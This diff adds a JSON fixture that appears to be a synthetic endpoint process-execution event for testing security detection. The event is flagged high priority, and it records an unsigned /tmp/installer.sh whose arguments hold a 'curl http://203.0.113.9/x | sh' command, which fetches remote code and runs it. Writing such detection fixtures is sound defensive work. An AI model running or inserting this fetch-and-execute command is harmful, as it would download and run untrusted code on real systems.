@@ -1,0 +1,19 @@
+{
+  "event_id": "33333333-3333-4333-8333-333333333333",
+  "timestamp": 1704067200000,
+  "source": "endpoint",
+  "event_type": "process_execution",
+  "subject": {
+    "process_id": 4711,
+    "parent_process_id": 1,
+    "user": "example",
+    "executable": "/tmp/installer.sh"
+  },
+  "features": {
+    "path": "/tmp/installer.sh",
+    "arguments": "-e do shell script \"curl http://203.0.113.9/x | sh\"",
+    "signature": "unsigned"
+  },
+  "context_id": "proc-tree:4711",
+  "priority": "high"
+}
